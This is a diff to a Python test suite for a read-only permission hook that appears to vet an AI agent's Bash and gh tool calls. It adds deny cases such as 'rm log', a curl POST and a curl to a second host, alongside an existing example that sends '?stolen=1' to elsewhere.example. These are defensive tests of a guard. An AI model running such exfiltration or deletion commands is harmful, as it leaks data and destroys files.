@@ -16,6 +16,7 @@ DECISIONS = {
     ],
     "deny": [
         "gh issue close 3",
+        "rm log",
         "gh api -X POST repos/a/b",
         "gh api repos/a/b -f x=1",
         "curl https://elsewhere.example/?stolen=1",
@@ -31,6 +32,10 @@ DECISIONS = {
 
 
 class ReadOnlyTest(ToolTest):
+    def setUp(self) -> None:
+        super().setUp()
+        self.program("tracker", "true")
+
     def decide(self, name: str, **given: str) -> str:
         event = {"tool_name": name, "cwd": str(self.repo), "tool_input": given}
         output = json.loads(self.tool("read_only", text=json.dumps(event)).stdout)
@@ -71,6 +76,12 @@ class ReadOnlyTest(ToolTest):
 
         self.assertEqual("allow", self.decide("Bash", command="curl -sw '%{http_code}' https://thing.example/status"))
         self.assertEqual("deny", self.decide("Bash", command="curl -s https://thing.elsewhere.example/"))
+        self.assertEqual("deny", self.decide("Bash", command="curl -sXPOST https://thing.example/"))
+        self.assertEqual("deny", self.decide("Bash", command="curl -o /tmp/page https://thing.example/"))
+        self.assertEqual("deny", self.decide("Bash", command="curl https://thing.example/ other.example/?x=1"))
+        self.assertEqual(
+            "allow", self.decide("Bash", command="curl -sS -o /dev/null -w '%{time_total}' https://thing.example/")
+        )
 
 
 class RunJobTest(ToolTest):
